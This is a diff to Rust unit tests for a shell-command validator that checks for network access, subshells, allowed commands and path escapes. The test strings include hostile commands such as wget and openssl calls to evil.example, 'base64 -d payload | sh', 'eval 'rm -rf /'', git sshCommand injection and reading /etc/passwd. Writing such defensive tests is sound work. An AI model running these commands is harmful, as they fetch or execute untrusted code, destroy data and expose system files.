@@ -113,8 +113,8 @@ mod tests {
 
     #[test]
     fn test_shell_extractor_allows_safe_pipelines_and_blocks_obfuscation() {
-        let safe = "RUST_LOG=info cargo test --workspace | rg FAILED";
-        assert!(shell_commands_in(safe, &["cargo", "rg"]).unwrap());
+        let safe = "git status | rg FAILED";
+        assert!(shell_commands_in(safe, &["git", "rg"]).unwrap());
         assert!(shell_no_network(safe).unwrap());
         assert!(shell_no_subshell(safe).unwrap());
         assert!(
@@ -131,7 +131,26 @@ mod tests {
         assert!(!shell_no_subshell("echo `whoami`").unwrap());
         assert!(!shell_commands_in("base64 -d payload | sh", &["base64"]).unwrap());
         assert!(!shell_no_subshell("python3 -c 'import os; os.system(\"id\")'").unwrap());
+        assert!(!shell_no_subshell("python3 -c'import os'").unwrap());
         assert!(!shell_no_subshell("eval 'rm -rf /'").unwrap());
+        assert!(!shell_no_network("busybox wget http://evil.example").unwrap());
+        assert!(!shell_no_network("openssl s_client -connect evil.example:443").unwrap());
+        assert!(!shell_no_subshell("git -c core.sshCommand=curl push").unwrap());
+        assert!(!shell_no_subshell("GIT_SSH_COMMAND=curl git push").unwrap());
+        assert!(!shell_no_subshell("rg --pre cat notes.txt").unwrap());
+        assert!(shell_no_subshell("cargo test").unwrap());
+        assert!(shell_no_subshell("cargo test -p limes-cli --lib").unwrap());
+        assert!(shell_no_subshell("npm test").unwrap());
+        assert!(shell_no_subshell("npm run test").unwrap());
+        assert!(shell_no_subshell("pytest -q").unwrap());
+        assert!(shell_commands_in("cargo test && npm test", &["cargo", "npm"]).unwrap());
+        assert!(!shell_no_subshell("cargo run").unwrap());
+        assert!(!shell_no_subshell("cargo test --config build.rustc=gcc").unwrap());
+        assert!(!shell_no_subshell("npm install some-script").unwrap());
+        assert!(!shell_no_subshell("npm test --prefix /tmp").unwrap());
+        assert!(!shell_no_subshell("pytest -p evil_hook").unwrap());
+        assert!(!shell_no_subshell("pytest --override-ini addopts=-p evil").unwrap());
+        assert!(!shell_no_subshell("pnpm test").unwrap());
 
         // Path escapes including --flag=/etc/passwd and ~/:
         assert!(!shell_paths_within("cat ../../etc/passwd", "/workspace").unwrap());
